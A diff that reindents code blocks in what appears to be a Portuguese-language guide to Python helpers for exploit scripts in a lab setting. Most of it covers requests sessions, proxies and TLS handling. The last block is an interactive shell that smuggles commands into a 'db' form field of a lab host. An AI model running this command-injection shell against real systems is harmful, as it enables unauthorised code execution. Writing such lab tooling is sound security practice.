@@ -52,29 +52,29 @@ proxies = {}
 s = requests.Session()
 
 def register(username, password):
-resp = s.post(target + "/register", data={"username":username, "password":password, "submit": "Register"}, proxies=proxies, verify=0)
-return resp
+    resp = s.post(target + "/register", data={"username":username, "password":password, "submit": "Register"}, proxies=proxies, verify=0)
+    return resp
 
 def login(username, password):
-resp = s.post(target + "/login", data={"username":username, "password":password, "submit": "Login"}, proxies=proxies, verify=0)
-return resp
+    resp = s.post(target + "/login", data={"username":username, "password":password, "submit": "Login"}, proxies=proxies, verify=0)
+    return resp
 
 def get_info(name):
-resp = s.post(target + "/projects", data={"name":name, }, proxies=proxies, verify=0)
-guid = re.match('<a href="\/info\/([^"]*)">' + name + '</a>', resp.text)[1]
-return guid
+    resp = s.post(target + "/projects", data={"name":name, }, proxies=proxies, verify=0)
+    guid = re.match('<a href="\/info\/([^"]*)">' + name + '</a>', resp.text)[1]
+    return guid
 
 def upload(guid, filename, data):
-resp = s.post(target + "/upload/" + guid, data={"submit": "upload"}, files={"file":(filename, data)}, proxies=proxies, verify=0)
-guid = re.match('"' + filename + '": "([^"]*)"', resp.text)[1]
-return guid
+    resp = s.post(target + "/upload/" + guid, data={"submit": "upload"}, files={"file":(filename, data)}, proxies=proxies, verify=0)
+    guid = re.match('"' + filename + '": "([^"]*)"', resp.text)[1]
+    return guid
 
 def json_search(guid, search_string):
-resp = s.post(target + "/api/search/" + guid + "/", json={"search":search_string}, headers={"Content-Type": "application/json"}, proxies=proxies, verify=0)
-return resp.json()
+    resp = s.post(target + "/api/search/" + guid + "/", json={"search":search_string}, headers={"Content-Type": "application/json"}, proxies=proxies, verify=0)
+    return resp.json()
 
 def get_random_string(guid, path):
-return ''.join(random.choice(string.ascii_letters) for i in range(10))
+    return ''.join(random.choice(string.ascii_letters) for i in range(10))
 ```
 ## Requisições preparadas para controle de payload
 
@@ -101,8 +101,8 @@ s = requests.Session()
 s.trust_env = False
 s.verify = "/path/to/lab-ca.pem"  # Prefer a lab CA over verify=False
 s.proxies = {
-"http": "http://127.0.0.1:8080",
-"https": "http://127.0.0.1:8080",
+    "http": "http://127.0.0.1:8080",
+    "https": "http://127.0.0.1:8080",
 }
 ```
 Mantenha uma sessão que use `verify=False` separada das sessões que exigem TLS verificado. No Requests anterior à versão 2.32.0, uma conexão aberta inicialmente com `verify=False` podia ser reutilizada para requisições posteriores da mesma origem, mesmo quando essas requisições especificavam `verify=True`; a atualização corrige esse problema no estado do pool, mas o isolamento também facilita a auditoria dos scripts de exploit.<sup>[[5]](#references)</sup>
@@ -115,11 +115,11 @@ limit = 2 * 1024 * 1024
 body = bytearray()
 
 with s.get(url, timeout=(3.05, 10), allow_redirects=False, stream=True) as r:
-print(r.status_code, r.headers.get("Location"))
-for chunk in r.iter_content(64 * 1024):
-if len(body) + len(chunk) > limit:
-raise ValueError("response exceeds limit")
-body.extend(chunk)
+    print(r.status_code, r.headers.get("Location"))
+    for chunk in r.iter_content(64 * 1024):
+        if len(body) + len(chunk) > limit:
+            raise ValueError("response exceeds limit")
+        body.extend(chunk)
 ```
 ## Comando Python para explorar um RCE
 
@@ -130,21 +130,21 @@ import re
 from cmd import Cmd
 
 class Terminal(Cmd):
-prompt = "Inject => "
+    prompt = "Inject => "
 
-def default(self, args):
-output = RunCmd(args)
-print(output)
+    def default(self, args):
+        output = RunCmd(args)
+        print(output)
 
 def RunCmd(cmd):
-data = { 'db': f'lol; echo -n "MYREGEXP"; {cmd}; echo -n "MYREGEXP2"' }
-r = requests.post('http://10.10.10.127/select', data=data)
-page = r.text
-m = re.search('MYREGEXP(.*?)MYREGEXP2', page, re.DOTALL)
-if m:
-return m.group(1)
-else:
-return 1
+    data = { 'db': f'lol; echo -n "MYREGEXP"; {cmd}; echo -n "MYREGEXP2"' }
+    r = requests.post('http://10.10.10.127/select', data=data)
+    page = r.text
+    m = re.search('MYREGEXP(.*?)MYREGEXP2', page, re.DOTALL)
+    if m:
+        return m.group(1)
+    else:
+        return 1
 
 
 term = Terminal()
